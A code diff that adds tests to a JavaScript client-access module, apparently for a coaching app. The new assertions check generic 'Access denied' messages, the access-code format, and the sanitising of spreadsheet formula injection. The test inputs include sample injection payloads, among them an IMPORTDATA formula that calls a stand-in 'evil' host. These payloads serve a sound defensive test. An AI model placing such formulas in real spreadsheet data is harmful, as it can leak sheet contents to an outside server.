@@ -368,8 +368,19 @@ const cancelledAccess = L.checkClientAccess(accessDb, { email: "cancel@example.c
 assert.equal(cancelledAccess.allowed, false);
 assert.match(cancelledAccess.reason, /Client status is Cancelled/);
 assert.equal(L.checkClientAccess(accessDb, { email: "meera@example.com", code: "HTS-WRNG" }, today, S).allowed, false);
-assert.equal(L.checkClientAccess(accessDb, { email: "meera@example.com", code: "HTS-WRNG" }, today, S).reason, "Wrong access code");
+assert.equal(L.checkClientAccess(accessDb, { email: "meera@example.com", code: "HTS-WRNG" }, today, S).reason, "Access denied");
+assert.equal(L.checkClientAccess(accessDb, { email: "nobody@example.com", code: "HTS-AB12" }, today, S).reason, "Access denied");
+assert.equal(L.checkClientAccess(accessDb, { email: "meera@example.com", code: "HTS-WRNG" }, today, S).client_id, undefined);
 assert.equal(L.checkClientAccess(accessDb, { email: "rev@example.com", code: "HTS-REVK" }, today, S).allowed, false);
+assert.match(L.newAnalyserCode({}), /^HTS-[A-Z0-9]{8}$/);
+const injected = L.analyserLogFromPayload({ id: "l1", activity_type: "mock_call", score: "=IMPORTDATA(\"http://evil\")", duration_minutes: "+12", blind_spots: "=IMPORTXML(\"x\")", prospect_type: "@SUM(A1)", created_at: "2026-12-20T10:00:00" }, accessDb.clients[0]);
+assert.notEqual(injected.id, "l1");
+assert.equal(injected.client_id, "c_live");
+assert.equal(injected.score, "");
+assert.equal(injected.duration_minutes, 12);
+assert.equal(injected.blind_spots, "'=IMPORTXML(\"x\")");
+assert.equal(injected.prospect_type, "'@SUM(A1)");
+assert.equal(L.sheetSafe("-1+1"), "'-1+1");
 
 const practiceDb = {
   clients: [
